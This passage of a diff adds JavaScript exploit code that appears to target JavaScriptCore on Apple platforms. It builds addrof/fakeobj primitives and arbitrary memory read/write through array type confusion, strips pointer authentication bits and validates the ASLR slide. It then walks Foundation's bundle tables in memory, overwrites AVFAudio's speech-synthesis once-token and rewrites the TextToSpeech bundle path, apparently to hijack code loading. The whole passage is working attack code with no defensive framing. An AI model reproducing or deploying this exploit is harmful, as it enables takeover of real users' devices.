+    return cands;
+  }
+  function objcStringBytes(raw) {
+    return pickPathString(collectStringCands(raw));
+  }
+  function dumpObjQ(tag, raw) {
+    const obj = asDataPtr(raw);
+    if (!obj) {
+      print(tag + '|raw=' + px(asBi(raw)) + '|tagged=' + (mapSlotTagged(raw) ? 1 : 0));
+      const ts = taggedStringGuess(raw);
+      if (ts) print(tag + '|tagstr=' + ts.slice(0, 40));
+      return;
+    }
+    const parts = ['p=' + px(obj)];
+    for (let o = 0n; o <= 0x40n; o += 8n) {
+      parts.push(o.toString(16) + '=' + px(rd64(obj + o)));
+    }
+    print(tag + '|' + parts.join('|'));
+  }
+  function scrapeFields(obj, tag) {
+    obj = asDataPtr(obj);
+    if (!obj) return;
+    let n = 0;
+    for (let o = 8n; o <= 0x80n && n < 8; o += 8n) {
+      try {
+        const raw = rd64(obj + o);
+        const cands = collectStringCands(raw);
+        const inlineA = readCString(obj + o, 24);
+        const inlineU = readUtf16CString(obj + o, 24);
+        const s = pickPathString(cands) || (cands[0] || '') || inlineA || inlineU;
+        if (s && s.length >= 2) {
+          print('tts_scrape|' + tag + '|off=' + o.toString(16) + '|' + s.slice(0, 60));
+          n++;
+        }
+      } catch (eS) {}
+    }
+  }
+  function bundlePathMatch(bundle, wantPath) {
+    const obj = looksLikeNSBundle(bundle) || isBundleObjPtr(bundle);
+    if (!obj) return false;
+    const offs = [0x08n, 0x10n, 0x18n, 0x20n, 0x28n, 0x30n, 0x38n, 0x40n, 0x48n, 0x50n, 0x58n, 0x60n, 0x68n, 0x70n, 0x78n, 0x80n];
+    function fieldHit(base) {
+      if (!base) return false;
+      for (let oi = 0; oi < offs.length; oi++) {
+        try {
+          const raw = rd64(base + offs[oi]);
+          if (pathEq(raw, wantPath)) return true;
+        } catch (eP) {}
+      }
+      for (let oi = 0; oi < offs.length; oi++) {
+        try {
+          const raw = rd64(base + offs[oi]);
+          if (pathLooksTTS(raw, wantPath)) return true;
+        } catch (eT) {}
+      }
+      return false;
+    }
+    if (fieldHit(obj)) return true;
+    const cf = nsBundleCFBundle(obj);
+    if (cf && fieldHit(cf)) return true;
+    if (objcStringBytes(obj).indexOf('TextToSpeech') >= 0) return true;
+    if (cf && objcStringBytes(cf).indexOf('TextToSpeech') >= 0) return true;
+    return false;
+  }
+  function pathLooksTTS(raw, wantPath) {
+    if (pathEq(raw, wantPath)) return true;
+    const s = objcStringBytes(raw);
+    if (!s) return false;
+    if (s.indexOf('TextToSpeech') >= 0) return true;
+    if (s.indexOf('AVFAudio') >= 0 && s.indexOf('Speech') >= 0) return true;
+    return false;
+  }
+  function scanPtrSlots(buffer, n, wantPath, tag) {
+    buffer = asDataPtr(buffer);
+    if (!buffer) return 0n;
+    const nU = Number(n) >>> 0;
+    if (nU < 1 || nU > 4096) return 0n;
+    const cap = nU;
+    let shown = 0;
+    for (let i = 0n; i < BigInt(cap); ++i) {
+      try {
+        const raw = rd64(buffer + 8n * i);
+        if (mapSlotJunk(raw)) continue;
+        if (shown < 6) {
+          print('bundle[' + tag + i + ']: ' + px(asDataPtr(raw) || 0n) + '|raw=' + px(raw) + '|np=' + px(biNoPAC(raw)));
+          shown++;
+        }
+        const obj = ttsBundleHit(raw, wantPath);
+        if (!obj || obj === buffer) continue;
+        return obj;
+      } catch (eSlot) {
+        print('bundle_err|' + tag + i.toString());
+      }
+    }
+    if (cap > 6) print('bundle_more|' + tag + '|n=' + cap);
+    return 0n;
+  }
+  function scanNSBundleList(buffer, n, wantPath, skipSelf) {
+    return scanPtrSlots(buffer, n, wantPath, '');
+  }
+  function scanTTSFromMap(wantPath) {
+    const mr = tableMapInfo();
+    const n = Number(mr.count & 0xffffffffn) >>> 0;
+    const cap = Number(mr.capacity & 0xffffffffn) >>> 0;
+    print('tts_walk|map|n=' + n + '|cap=' + cap + '|keys=' + px(mr.keys) + '|vals=' + px(mr.values));
+    if (!mr.values && !mr.keys) return 0n;
+    if (n > 4096 && cap > 4096) {
+      print('tts_walk|map|skip|n=' + n + '|cap=' + cap);
+      return 0n;
+    }
+    const scanN = Math.min(Math.max(cap || 0, n || 0, 8), 4096);
+    let shown = 0;
+    let dumped = 0;
+    let nBundle = 0;
+    let nCF = 0;
+    let nTtsKey = 0;
+    let nEmpty = 0;
+    let nOdd = 0;
+    let nHeap = 0;
+    let lastK = 0n;
+    let lastV = 0n;
+    const pathBits = [];
+    const scrapeBits = [];
+    for (let i = 0n; i < BigInt(scanN); ++i) {
+      try {
+        const kRaw = mr.keys ? rd64(mr.keys + i * 8n) : 0n;
+        const vRaw = mr.values ? rd64(mr.values + i * 8n) : 0n;
+        if (mapSlotEmpty(kRaw) && mapSlotEmpty(vRaw)) {
+          nEmpty++;
+          continue;
+        }
+        if (mapSlotTagged(kRaw) || mapSlotTagged(vRaw)) nOdd++;
+        if (isBundleObjPtr(kRaw) || isBundleObjPtr(vRaw)) nHeap++;
+        if (kRaw === lastK && vRaw === lastV) continue;
+        if (kRaw === vRaw && vRaw === lastV) continue;
+        lastK = kRaw;
+        lastV = vRaw;
+        if (shown < 8) {
+          print('tts_walk|map|slot|' + i.toString() + '|k=' + px(kRaw) + '|v=' + px(vRaw));
+          shown++;
+        } else if ((Number(i) & 7) === 0) {
+          print('tts_walk|map|i=' + i.toString());
+        }
+        if (dumped < 2 && (isBundleObjPtr(kRaw) || isBundleObjPtr(vRaw))) {
+          dumpObjQ('tts_dump|k' + i.toString(), kRaw);
+          dumpObjQ('tts_dump|v' + i.toString(), vRaw);
+          scrapeFields(kRaw, 'k' + i.toString());
+          scrapeFields(vRaw, 'v' + i.toString());
+          dumped++;
+        }
+        const hit = ttsBundleHit(vRaw, wantPath) || ttsBundleHit(kRaw, wantPath);
+        const keyTTS = pathLooksTTS(kRaw, wantPath);
+        if (keyTTS) nTtsKey++;
+        if (looksLikeCFString(kRaw) || looksLikeCFString(vRaw)) nCF++;
+        if (nsBundleCFBundle(vRaw) || nsBundleCFBundle(kRaw)) nBundle++;
+        if (pathBits.length < 4) {
+          const ks = objcStringBytes(kRaw);
+          const vs = objcStringBytes(vRaw);
+          const bit = ks || vs;
+          if (bit) pathBits.push(bit.slice(0, 40));
+        }
+        if (scrapeBits.length < 6) {
+          const kc = collectStringCands(kRaw);
+          const vc = collectStringCands(vRaw);
+          const any = (kc[0] || vc[0] || '');
+          if (any) scrapeBits.push(any.slice(0, 40));
+        }
+        if (hit) return hit;
+        if (keyTTS) {
+          const vObj = isBundleObjPtr(vRaw);
+          if (vObj) return vObj;
+        }
+      } catch (eSlot) {
+        print('tts_walk|map|slot_err|' + i.toString());
+      }
+    }
+    print('tts_walk|map|stat|empty=' + nEmpty + '|odd=' + nOdd + '|heap=' + nHeap);
+    print('tts_walk|map|done|n=' + scanN + '|nb=' + nBundle + '|cf=' + nCF + '|ttskey=' + nTtsKey);
+    if (pathBits.length) print('tts_walk|map|paths|' + pathBits.join('|'));
+    if (scrapeBits.length) print('tts_walk|map|scrape|' + scrapeBits.join('|'));
+    return 0n;
+  }
+  function scanHashTable(ht, wantPath, tag) {
+    ht = asDataPtr(ht);
+    if (!ht) return 0n;
+    const count = Number(asBi(rd64(ht + 0x28n)) & 0xffffffffn) >>> 0;
+    const capacity = Number(asBi(rd64(ht + 0x30n)) & 0xffffffffn) >>> 0;
+    const items = asDataPtr(rd64(ht + 8n));
+    if (!looksLikeHashTable(ht)) {
+      print('tts_walk|ht|' + tag + '|skip|n=' + count + '|cap=' + capacity);
+      return 0n;
+    }
+    print('tts_walk|ht|' + tag + '|n=' + count + '|cap=' + capacity + '|items=' + px(items));
+    const scanN = (capacity >= 1 && capacity <= 4096) ? capacity : ((count >= 1 && count <= 4096) ? count : 0);
+    if (items && scanN) {
+      const hit = scanPtrSlots(items, scanN, wantPath, tag);
+      if (hit) return hit;
+    }
+    const objs = asDataPtr(rd64(ht + 0x10n));
+    if (objs && objs !== items) {
+      if (isDyldCachePtr(objs)) {
+        print('tts_walk|set|' + tag + '|skip_cache|' + px(objs));
+      } else {
+        const nSet = Math.min(Math.max(scanN || 64, 8), 512);
+        print('tts_walk|set|' + tag + '|objs=' + px(objs));
+        const hit = scanPtrSlots(objs, nSet, wantPath, tag + 's');
+        if (hit) return hit;
+      }
+    }
+    return 0n;
+  }
+  function mixLowBits(value, clearMask, bits) {
+    value = asBi(value);
+    bits = asBi(bits);
+    return (value & clearMask) | bits;
+  }
+  function write32n(addr, u32) {
+    const cur = p.read64(addr);
+    p.write64(addr, mixLowBits(cur, ~0xffffffffn, BigInt(u32) & 0xffffffffn));
+  }
+  function seedTokenVerify(tok, tag) {
+    const addr = p.offsets.AVFAudio__AVLoadSpeechSynthesisImplementation_onceToken;
+    const want = BigInt(tok) & ~3n;
+    for (let i = 0; i < 8; i++) {
+      p.write64(addr, want);
+      try {
+        if (p.read64(addr) === want) {
+          print('once_seed|' + tag + '|ok');
+          return true;
+        }
+      } catch (eRd) {}
+    }
+    print('once_seed|' + tag + '|fail');
+    return false;
+  }
+  function isMarkJSValue(v) {
+    v = asBi(v);
+    const lo = v & 0xffffffffn;
+    if (lo !== 0x11111111n && lo !== 0x22222222n && lo !== 0x33333333n && lo !== 0x44444444n) return false;
+    const hi = v >> 32n;
+    return hi === 0xfffe0000n || hi === 0n;
+  }
+  function threadPortOf(thread) {
+    try {
+      const uid = BigInt(p.read32(thread + 0x30n));
+      const port = BigInt(p.read32(thread + 0x34n));
+      if (!(uid >= 1n && uid < 0x10000n && port >= 0x100n && port < 0x10000000n && (port & 0xffn) !== 0n)) {
+        print('bad_uid_port|' + px(thread));
+        return 0n;
+      }
+      return port;
+    } catch (eP) { return 0n; }
+  }
+  function plantClassOnBitmap(bitmapCell, cls) {
+    bitmapCell = asBi(bitmapCell);
+    if (!bitmapCell) {
+      print('bitmap_skip|cell');
+      return 0n;
+    }
+    if (isMarkJSValue(bitmapCell)) {
+      print('bitmap_skip|mark');
+      return 0n;
+    }
+    const cell = asAddr(bitmapCell) || asDataPtr(bitmapCell);
+    if (!cell) {
+      print('bitmap_skip|not_js|' + px(bitmapCell));
+      return 0n;
+    }
+    dumpObjQ('bitmap_dump', cell);
+    const wrapOffs = [0x18n, 0x10n, 0x20n, 0x28n, 0x08n];
+    const bufOffs = [0x10n, 0x18n, 0x20n, 0x08n];
+    for (let wi = 0; wi < wrapOffs.length; wi++) {
+      const wrappedBitmap = asDataPtr(rd64(cell + wrapOffs[wi])) || asAddr(rd64(cell + wrapOffs[wi]));
+      if (!wrappedBitmap || wrappedBitmap === cell) continue;
+      for (let bi = 0; bi < bufOffs.length; bi++) {
+        const imageBuffer = asDataPtr(rd64(wrappedBitmap + bufOffs[bi])) || asAddr(rd64(wrappedBitmap + bufOffs[bi]));
+        if (!imageBuffer || imageBuffer === wrappedBitmap || imageBuffer === cell) continue;
+        print('bitmap_wrap|ok|w=' + wrapOffs[wi].toString(16) + '|b=' + bufOffs[bi].toString(16) + '|ib=' + px(imageBuffer));
+        p.write64(imageBuffer + 0x20n, cls);
+        return imageBuffer;
+      }
+      const direct = asDataPtr(rd64(wrappedBitmap + 0x20n));
+      if (direct && direct !== wrappedBitmap) {
+        print('bitmap_wrap|direct|w=' + wrapOffs[wi].toString(16) + '|ib=' + px(direct));
+        p.write64(direct + 0x20n, cls);
+        return direct;
+      }
+    }
+    print('bitmap_skip|wrap');
+    return 0n;
+  }
+  function makeCString(str) {
+    p.cstrBufs = p.cstrBufs || [];
+    const buf = new BigUint64Array(0x40);
+    p.cstrBufs.push(buf);
+    const data = buf.data();
+    const full = str + '\0';
+    for (let i = 0; i < full.length; i += 8) {
+      let q = 0n;
+      for (let j = 0; j < 8 && i + j < full.length; j++)
+        q |= BigInt(full.charCodeAt(i + j)) << BigInt(8 * j);
+      p.write64(data + BigInt(i), q);
+    }
+    return { ptr: data, len: BigInt(str.length) };
+  }
+  function looksLikeHashTable(ht) {
+    ht = asDataPtr(ht);
+    if (!ht) return false;
+    const cap = Number(asBi(rd64(ht + 0x30n)) & 0xffffffffn) >>> 0;
+    const count = Number(asBi(rd64(ht + 0x28n)) & 0xffffffffn) >>> 0;
+    const items = asDataPtr(rd64(ht + 8n));
+    if (!items) return false;
+    if (cap < 1 || cap > 4096) return false;
+    if (count > cap) return false;
+    return true;
+  }
+  function looksLikePtrVec30(col) {
+    col = asDataPtr(col);
+    if (!col) return false;
+    const items = asDataPtr(rd64(col + 8n));
+    if (!items) return false;
+    const n = Number(asBi(rd64(col + 0x30n)) & 0xffffffffn) >>> 0;
+    return n >= 1 && n <= 4096;
+  }
+  function looksLikeNSMapTable(map) {
+    map = asDataPtr(map);
+    if (!map) return false;
+    const count = Number(asBi(rd64(map + 0x48n)) & 0xffffffffn) >>> 0;
+    const cap = Number(asBi(rd64(map + 0x50n)) & 0xffffffffn) >>> 0;
+    if (cap < 1 || cap > 4096) return false;
+    if (count > cap) return false;
+    const keys = asDataPtr(rd64(map + 8n));
+    const vals = asDataPtr(rd64(map + 0x28n));
+    return !!(keys || vals);
+  }
+  function scanPtrVec30(col, wantPath, tag) {
+    col = asDataPtr(col);
+    if (!col) return 0n;
+    const items = asDataPtr(rd64(col + 8n));
+    const n = Number(asBi(rd64(col + 0x30n)) & 0xffffffffn) >>> 0;
+    if (!looksLikePtrVec30(col)) {
+      print('tts_walk|vec|' + tag + '|skip|n=' + n);
+      return 0n;
+    }
+    const scanN = n;
+    print('tts_walk|vec|' + tag + '|n=' + n + '|items=' + px(items));
+    if (!items || !scanN) return 0n;
+    return scanPtrSlots(items, scanN, wantPath, tag + 'v');
+  }
+  function childLooksLikeBundleStore(child) {
+    child = asDataPtr(child);
+    if (!child) return false;
+    return looksLikeHashTable(child) || looksLikePtrVec30(child);
+  }
+  function looksLikeBundleTables(t) {
+    t = asDataPtr(t);
+    if (!t) return false;
+    if (isDyldCachePtr(t)) return false;
+    if (nsBundleCFBundle(t)) return false;
+    if (childLooksLikeBundleStore(rd64(t + 0x20n))) return true;
+    if (childLooksLikeBundleStore(rd64(t + 0x18n))) return true;
+    if (childLooksLikeBundleStore(rd64(t + 0x10n))) return true;
+    const map = asDataPtr(rd64(t + 0x28n));
+    if (map && !isDyldCachePtr(map) && (looksLikeNSMapTable(map) || looksLikeHashTable(map))) return true;
+    return false;
+  }
+  const ttsSeenTables = Object.create(null);
+  function scanTablesShape(base, maxOff, tag) {
+    base = asBi(base);
+    if (!base) return 0n;
+    const lim = BigInt(maxOff);
+    for (let d = -lim; d <= lim; d += 8n) {
+      const raw = rd64(base + d);
+      if (mapSlotEmpty(raw)) continue;
+      const t = isBundleObjPtr(raw);
+      if (!t) continue;
+      if (ttsSeenTables[t.toString()]) continue;
+      if (looksLikeBundleTables(t)) {
+        print('tts_tables_shape|' + tag + '|off=' + d.toString(16) + '|t=' + px(t));
+        return t;
+      }
+    }
+    return 0n;
+  }
+  function dumpBssQ(loc, tag) {
+    loc = asBi(loc);
+    if (!loc) return;
+    const parts = [tag, 'loc=' + px(loc)];
+    for (let d = -0x20n; d <= 0x20n; d += 8n) {
+      parts.push((d < 0n ? '-' : '') + (d < 0n ? (-d).toString(16) : d.toString(16)) + '=' + px(rd64(loc + d)));
+    }
+    print(parts.join('|'));
+  }
+  function readNSBundleTables() {
+    const loc = p.offsets.Foundation__NSBundleTables_bundleTables_value;
+    function accept(raw, tag, verbose, requireShape) {
+      const tables = isBundleObjPtr(raw) || asDataPtr(raw);
+      if (verbose) print('NSBundleTables: ' + px(tables) + '|raw=' + px(asBi(raw)) + '|loc=' + px(asBi(loc)) + '|' + tag);
+      if (!tables || isDyldCachePtr(tables)) return 0n;
+      if (!requireShape || looksLikeBundleTables(tables) || looksLikeHashTable(tables) || looksLikePtrVec30(tables)) {
+        if (!verbose) print('NSBundleTables: ' + px(tables) + '|raw=' + px(asBi(raw)) + '|' + tag + '|ok');
+        return tables;
+      }
+      return 0n;
+    }
+    function isSentinel(raw) {
+      raw = asBi(raw);
+      return !raw || raw === 0xffffffffffffffffn || raw === 0xffffffffn;
+    }
+    let tables = 0n;
+    if (loc) dumpBssQ(loc, 'NSBundleTables|bss');
+    const raw0 = loc ? asBi(p.read64(loc)) : 0n;
+    tables = accept(raw0, 'try0', true, false);
+    if (!tables && loc) {
+      for (let d = -4n; d <= 6n; ++d) {
+        if (d === 0n) continue;
+        const adj = asBi(p.read64(loc + d * 8n));
+        print('NSBundleTables|adj' + d.toString() + '|raw=' + px(adj));
+        tables = accept(adj, 'adj' + d, false, true);
+        if (tables) break;
+      }
+    }
+    if (!tables && loc && !isSentinel(raw0)) {
+      for (let attempt = 1; attempt < 6 && !tables; attempt++) {
+        const t0 = Date.now();
+        while (Date.now() - t0 < 8) {}
+        tables = accept(asBi(p.read64(loc)), 'try' + attempt, false, false);
+      }
+    }
+    if (!tables && loc) tables = scanTablesShape(loc, 0x80, 'bss');
+    if (!tables && p.offsets.NSConcreteMapTable_countOff) {
+      tables = scanTablesShape(p.offsets.NSConcreteMapTable_countOff, 0x80, 'mapoff');
+    }
+    if (!tables && p.offsets.CoreServices__OBJC_CLASS__LSApplicationRestrictionsManager) {
+      tables = scanTablesShape(p.offsets.CoreServices__OBJC_CLASS__LSApplicationRestrictionsManager, 0x80, 'ls');
+    }
+    if (tables) {
+      p.NSBundleTables = tables;
+      return tables;
+    }
+    print('tts_tables_miss|loc=' + px(asBi(loc)));
+    return 0n;
+  }
+  function walkTablesObject(tables, wantPath) {
+    tables = asDataPtr(tables);
+    if (!tables) return 0n;
+    const sk = tables.toString();
+    if (ttsSeenTables[sk]) {
+      print('tts_walk|tables|seen|' + px(tables));
+      return 0n;
+    }
+    ttsSeenTables[sk] = 1;
+    p.NSBundleTables = tables;
+    let hit = 0n;
+    try {
+      hit = scanTTSFromMap(wantPath);
+    } catch (eMap) {
+      print('tts_walk|map|err');
+    }
+    if (hit) {
+      print('tts_walk|map|ok');
+      return hit;
+    }
+    const seenKid = Object.create(null);
+    function tryKid(child, tag) {
+      child = asDataPtr(child);
+      if (!child || child === tables) return 0n;
+      const sk = child.toString();
+      if (seenKid[sk]) return 0n;
+      seenKid[sk] = 1;
+      try {
+        if (ttsBundleHit(child, wantPath)) {
+          print('tts_walk|kid|' + tag + '|bundle');
+          return child;
+        }
+        let h = scanHashTable(child, wantPath, tag);
+        if (h) {
+          print('tts_walk|ht|' + tag + '|ok');
+          return h;
+        }
+        h = scanPtrVec30(child, wantPath, tag);
+        if (h) {
+          print('tts_walk|vec|' + tag + '|ok');
+          return h;
+        }
+      } catch (eKid) {
+        print('tts_walk|kid_err|' + tag);
+      }
+      return 0n;
+    }
+    const kids = [
+      [0x20n, 'fw'],
+      [0x18n, 'bd'],
+      [0x10n, 'st'],
+      [0x28n, 'mp']
+    ];
+    for (let i = 0; i < kids.length; i++) {
+      const off = kids[i][0];
+      const tag = kids[i][1];
+      const child = asDataPtr(rd64(tables + off));
+      if (tag === 'fw') print('loadedFrameworks: ' + px(child));
+      if (tag === 'bd') print('loadedBundles: ' + px(child));
+      hit = tryKid(child, tag);
+      if (hit) return hit;
+    }
+    for (let off = 0n; off <= 0x80n; off += 8n) {
+      hit = tryKid(rd64(tables + off), 'o' + off.toString(16));
+      if (hit) return hit;
+    }
+    const mrSelf = tableMapInfo();
+    const mapLived = mrSelf && ((Number(mrSelf.count & 0xffffffffn) >>> 0) >= 1) &&
+      ((Number(mrSelf.count & 0xffffffffn) >>> 0) <= 4096) && (mrSelf.keys || mrSelf.values);
+    if (!mapLived) {
+      hit = scanHashTable(tables, wantPath, 'self');
+      if (hit) {
+        print('tts_walk|ht|self|ok');
+        return hit;
+      }
+      hit = scanPtrVec30(tables, wantPath, 'self');
+      if (hit) {
+        print('tts_walk|vec|self|ok');
+        return hit;
+      }
+    }
+    return 0n;
+  }
+  function ttsAnchorList() {
+    const o = p.offsets || {};
+    return [
+      o.Foundation__NSBundleTables_bundleTables_value,
+      o.NSConcreteMapTable_countOff,
+      o.CoreServices__OBJC_CLASS__LSApplicationRestrictionsManager,
+      o.libsystem_c__atexit_mutex,
+      o.TextToSpeech__OBJC_CLASS__TtC12TextToSpeech27TTSMagicFirstPartyAudioUnit,
+      o.AVFAudio__OBJC_CLASS__AVSpeechSynthesisProviderRequest,
+      o.AVFAudio__OBJC_CLASS__AVSpeechSynthesisMarker,
+      o.CFNetwork__gConstantCFStringValueTable,
+      o.emptyString,
+      o.free_slabs
+    ];
+  }
+  function scanTTSAnchors(wantPath) {
+    const anchors = ttsAnchorList();
+    for (let i = 0; i < anchors.length; i++) {
+      const base = asBi(anchors[i]);
+      if (!base) continue;
+      const wrap = scanTablesShape(base, 0x400, 'a' + i);
+      if (wrap) {
+        const hit = walkTablesObject(wrap, wantPath);
+        if (hit) {
+          print('tts_walk|anchor|ok');
+          return hit;
+        }
+      }
+      for (let d = -0x80n; d <= 0x80n; d += 8n) {
+        const cand = asDataPtr(rd64(base + d));
+        if (!cand) continue;
+        if (looksLikeHashTable(cand)) {
+          const hit = scanHashTable(cand, wantPath, 'ah' + i);
+          if (hit) {
+            print('tts_walk|ht|anchor|ok');
+            return hit;
+          }
+        }
+        if (looksLikePtrVec30(cand)) {
+          const hit = scanPtrVec30(cand, wantPath, 'av' + i);
+          if (hit) {
+            print('tts_walk|vec|anchor|ok');
+            return hit;
+          }
+        }
+      }
+    }
+    return 0n;
+  }
+  function findTTSBundle(wantPath) {
+    const tables = readNSBundleTables();
+    if (tables) {
+      const hit = walkTablesObject(tables, wantPath);
+      if (hit) return hit;
+      print('tts_walk|tables|miss');
+    } else {
+      print('tts_tables_miss');
+    }
+    const anchored = scanTTSAnchors(wantPath);
+    if (anchored) return anchored;
+    return 0n;
+  }
+  function rearmBundlePath(bundle, cstr) {
+    bundle = asDataPtr(bundle);
+    if (!bundle || !cstr || !cstr.ptr) {
+      print('rearm_skip');
+      return false;
+    }
+    const table = p.offsets.CFNetwork__gConstantCFStringValueTable;
+    if (!table) {
+      print('rearm_skip|table');
+      return false;
+    }
+    p.write64(table + 0x10n, cstr.ptr);
+    p.write64(table + 0x18n, cstr.len);
+    const cf = asDataPtr(rd64(bundle + 0x10n)) || asDataPtr(p.TextToSpeech_CFBundle);
+    if (cf) {
+      p.write64(cf + 0x68n, table);
+      p.write8(cf + 0x34n, 0n);
+    }
+    p.write64(bundle + 8n, 0x40008n);
+    print('rearm|ok|len=' + cstr.len.toString(16));
+    return true;
+  }
+  function mapTableFieldOff(raw, fallback) {
+    let off = asBi(raw);
+    if (!off) off = asBi(fallback);
+    if (!off) return 0n;
+    if (off < 0x1000n) return off;
+    return BigInt(p.read32(off));
+  }
+  function tableMapInfo() {
+    const tables = p.NSBundleTables || readNSBundleTables();
+    if (!tables) return { map: 0n, count: 0n, capacity: 0n, keys: 0n, values: 0n };
+    const map = asDataPtr(p.read64(tables + 0x28n));
+    if (!map) return { map: 0n, count: 0n, capacity: 0n, keys: 0n, values: 0n };
+    const countOff = mapTableFieldOff(p.offsets.NSConcreteMapTable_countOff, 0x48n);
+    const keysOff = mapTableFieldOff(p.offsets.NSConcreteMapTable_keysOff, 0x8n);
+    const valuesOff = mapTableFieldOff(p.offsets.NSConcreteMapTable_valuesOff, 0x28n);
+    return {
+      map,
+      count: asBi(p.read64(map + countOff)),
+      capacity: asBi(p.read64(map + 0x50n)),
+      keys: asDataPtr(p.read64(map + keysOff)),
+      values: asDataPtr(p.read64(map + valuesOff))
+    };
+  }
+  function findTTSMapSlot() {
+    const mr = tableMapInfo();
+    let slot = 0n, orig = 0n, borrow = 0n;
+    const n = Number(mr.count & 0xffffffffn) >>> 0;
+    const cap = Number(mr.capacity & 0xffffffffn) >>> 0;
+    const scanN = Math.min(Math.max(cap || 0, n || 0, 8), 4096);
+    if (!mr.values) {
+      p.ttMap = { slot: 0n, orig: 0n, borrow: 0n };
+      print('tt_map|slot=0|borrow=0');
+      return p.ttMap;
+    }
+    for (let i = 0n; i < BigInt(scanN); ++i) {
+      const raw = asBi(p.read64(mr.values + i * 8n));
+      const v = asDataPtr(raw);
+      if (v && (v === p.TextToSpeech_NSBundle || pathEq(v, p.TextToSpeech_NSBundle))) {
+        slot = mr.values + i * 8n;
+        orig = raw;
+      } else if (!borrow && v && asDataPtr(p.read64(v + 0x10n))) {
+        borrow = v;
+      }
+    }
+    p.ttMap = { slot, orig, borrow };
+    print('tt_map|slot=' + px(slot) + '|borrow=' + (borrow ? px(borrow) : '0'));
+    return p.ttMap;
+  }
+  function markerTag(id) {
+    return typeof id === 'bigint' ? (id & 0xffffffffn) : 0n;
+  }
+
+  function isHeapPtrWorker(v) {
+    if (typeof v !== 'bigint' || v === 0n) return false;
+    if ((v & 7n) !== 0n) return false;
+    const hi = Number((v >> 32n) & 0xffffffffn);
+    if (hi >= 0x7ff0) return false;
+    if (hi >= 1 && hi <= 0x40) return true;
+    if (hi >= 0x1000 && hi <= 0x3000) return true;
+    if (hi === 0 && v >= 0x10000n && v < 0x80000000n) return true;
+    return false;
+  }
+
+  function verifyAddrofWorker(addrofFn) {
+    try {
+      const a = { tag: 'a' };
+      const b = { tag: 'b' };
+      const pa = addrofFn(a);
+      const pb = addrofFn(b);
+      if (typeof pa !== 'bigint' || typeof pb !== 'bigint' || pa === 0n || pb === 0n) return false;
+      if (pa === pb) return false;
+      const pa2 = addrofFn(a);
+      if (pa !== pa2) return false;
+      return isHeapPtrWorker(pa) && isHeapPtrWorker(pb);
+    } catch (e) {
+      return false;
+    }
+  }
+
+  function validateWorkerRW() {
+    try {
+      if (!p.addrof || typeof p.read64 !== 'function' || typeof p.write64 !== 'function') return false;
+      const pfAddr = p.addrof(parseFloat);
+      if (!isHeapPtrWorker(pfAddr)) return false;
+      const exe = p.read64(pfAddr + 0x18n);
+      if (!isHeapPtrWorker(exe)) return false;
+      const gfp = biNoPAC(p.read64(exe + 0x28n));
+      if (gfp < 0x180000000n || gfp > 0x400000000n) return false;
+      const probe = new ArrayBuffer(0x20);
+      const addr = p.addrof(probe);
+      if (!isHeapPtrWorker(addr)) return false;
+      const slot = addr + 0x10n;
+      const saved = p.read64(slot);
+      const marker = 0x434130414243n;
+      p.write64(slot, marker);
+      const got = p.read64(slot);
+      p.write64(slot, saved);
+      return got === marker;
+    } catch (e) {
+      print('validate_rw_fail|' + String(e).slice(0, 40));
+      return false;
+    }
+  }
+
+  function eggStillLiveWorker() {
+    try {
+      const egg = 0x4331304142430000n;
+      const cur = BigInt.fromDouble(unboxed_arr[0]);
+      return cur === egg || cur === (egg ^ 1n);
+    } catch (e) {
+      return false;
+    }
+  }
+
+  function validateSlideWorker(slide, offsets) {
+    slide = typeof slide === 'bigint' ? slide : BigInt(slide || 0);
+    if (slide === 0n) return { ok: true, slide: 0n };
+    if (slide < 0n || slide > 0x80000000n || (slide & 0xfffn) !== 0n) {
+      print('slide_reject|' + biHex(slide));
+      return { ok: false, slide: 0n };
+    }
+    if (offsets && offsets.JavaScriptCore__globalFuncParseFloat && p && typeof p.read64 === 'function') {
+      try {
+        let ref = offsets.JavaScriptCore__globalFuncParseFloat;
+        if (typeof ref !== 'bigint') ref = BigInt(ref);
+        const base = (ref + slide) & ~0xfffn;
+        const magic = p.read64(base);
+        const lo = Number(magic & 0xffffffffn);
+        const hi = Number((magic >> 32n) & 0xffffffffn);
+        if (lo === 0xfeedface || hi === 0xfeedface || lo === 0xcefaedfe) {
+          return { ok: true, slide };
+        }
+        print('slide_reject|no_mach_o|' + biHex(slide));
+        return { ok: false, slide: 0n };
+      } catch (e) {
+        print('slide_reject|probe_err|' + biHex(slide));
+        return { ok: false, slide: 0n };
+      }
+    }
+    return { ok: true, slide };
+  }
+
+  function buildScribbleModuleStyle() {
+    p.addrof = function addrof(o) {
+      boxed_arr[0] = o;
+      return BigInt.fromDouble(unboxed_arr[0]);
+    };
+    p.fakeobj = function fakeobj(addr) {
+      unboxed_arr[0] = biAsDouble(addr);
+      return boxed_arr[0];
+    };
+    if (eggStillLiveWorker()) {
+      print('scribble_skip|egg_live');
+      return false;
+    }
+    print('scribble|overlap|egg_gone');
+    const junk0 = new Array(4).fill(1.1);
+    junk0[0] = 1.1;
+    junk0[1] = 1.1;
+    const scribble_element = new Array(4).fill(1.1);
+    scribble_element[0] = 1.1;
+    scribble_element[1] = 1.1;
+    const results = new Array(2).fill(1.1);
+    results[0] = 1.1;
+    results[1] = 1.1;
+    const change_scribble_holder = { p1: p.fakeobj(0x0108240700006000n), p2: scribble_element };
+    const change_scribble = p.fakeobj(p.addrof(change_scribble_holder) + 0x10n);
+    for (let i = 0; i < 2; i++) {
+      results[i] = (i === 0 ? change_scribble : junk0)[0];
+    }
+    change_scribble_holder.p1 = results[0];
+    scribble_element.p3 = 1.1;
+    scribble_element[0] = 1.1;
+    let double_array_cell = BigInt.fromDouble(change_scribble[0]);
+    change_scribble_holder.p1 = p.fakeobj(double_array_cell);
+    const original_cell = change_scribble[0];
+    p.write64 = function (addr, value) {
+      change_scribble[0] = original_cell;
+      change_scribble[1] = biAsDouble(addr + 0x10n);
+      if (value === 0n) {
+        scribble_element.p3 = 1;
+        delete scribble_element.p3;
+      } else if (value < 0x2000000000000n) {
+        scribble_element.p3 = p.fakeobj(value);
+      } else if (value <= 0x7ff2000000000000n || value >= 0x8002000000000000n && value <= 0xfff0000000000000n) {
+        scribble_element.p3 = biAsDouble(biSub(value, 0x2000000000000n));
+      } else {
+        let off_addr = biAdd(addr, 8n);
+        let off_val = p.read64(off_addr);
+        let [hi, lo] = biAsInt32s(value);
+        scribble_element.p3 = hi;
+        change_scribble[1] = biAsDouble(addr + 0x14n);
+        scribble_element.p3 = lo;
+        p.write64(off_addr, off_val);
+      }
+    };
+    change_scribble[1] = biAsDouble(biAdd(p.addrof(read64_biguint64arr), 8n));
